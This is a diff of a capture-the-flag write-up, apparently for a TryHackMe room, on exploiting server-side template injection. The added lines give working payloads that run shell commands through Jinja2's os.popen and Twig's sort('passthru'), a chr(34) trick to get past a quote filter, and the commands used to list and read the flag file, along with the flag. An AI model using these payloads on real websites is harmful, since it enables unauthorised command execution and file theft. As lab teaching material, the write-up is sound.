@@ -1,4 +1,4 @@
-#Given a website 
+<img width="1049" height="85" alt="image" src="https://github.com/user-attachments/assets/e92efcd7-bd41-4e6f-870e-68827cd10808" />#Given a website 
 
 <img width="1865" height="956" alt="image" src="https://github.com/user-attachments/assets/cbb6c14a-5187-47fd-ad7b-faba5f884256" />
 
@@ -238,13 +238,42 @@ Now we need a RCE payload:
 When I entered I got: 
 <img width="717" height="263" alt="image" src="https://github.com/user-attachments/assets/79759e51-86b9-4e89-ac92-daee05fc82db" />
 So it cuts down my RCE, lets count the original and the after math and then see:
-len(after_cut) = 68
-``` {{ config.__class__.from_envvar.__globals__.__builtins__.__import__( ```
+after a couple of tries I understood that it cuts all text after the first " appearence.
+So for the payload : ```{{ cycler.__init__.__globals__.os.popen('cat ../../flags").read() }}```
+The filter will do: ```{{ cycler.__init__.__globals__.os.popen('cat ../../flags ```
 
-so we need a paylod that is up to 68 char's.
-After a more check I see that it does filter out because I enters aaaa... 98 times and it inserted it.
+and for: ```{{ cycler.__init__.__globals__.os.popen("cat ../../flags').read() }}```
+we will get: ```{{ cycler.__init__.__globals__.os.popen(```
+
+solution: 
+```
+{{ cycler.__init__.__globals__.os.popen(chr(34) + 'cat ../../flags' +chr(34) ).read() }}
+```
+chr(34) = "
+
+error: 
+<img width="1793" height="104" alt="image" src="https://github.com/user-attachments/assets/eaf50866-e205-4d7d-b755-7defbbec1b56" />
+
+
+After exploring inside: ```https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Server%20Side%20Template%20Injection/PHP.md```
+I built the payload:
+```{{['id','']|sort('passthru')}}```
+response: 
+<img width="1049" height="85" alt="image" src="https://github.com/user-attachments/assets/e8579b87-0c92-45bf-9534-3c9eb6a24692" />
+
+meaning it worked! 
+
+no we just need to find the file:
+payload: ```{{['ls /flags','']|sort('passthru')}}```
+response:
+<img width="1049" height="85" alt="image" src="https://github.com/user-attachments/assets/d52f85a7-b244-4edd-aa18-3c6700277f59" />
+
+payload: ```{{['cat /flags/5d8af1dc14503c7e4bdc8e51a3469f48.txt','']|sort('passthru')}}```
+
+and then we get the flag: ```THM{5735172b6c147f4dd649872f73e0fdea}```
 
 
 
+But I still want to use reverse shell so lets try again!
 
 
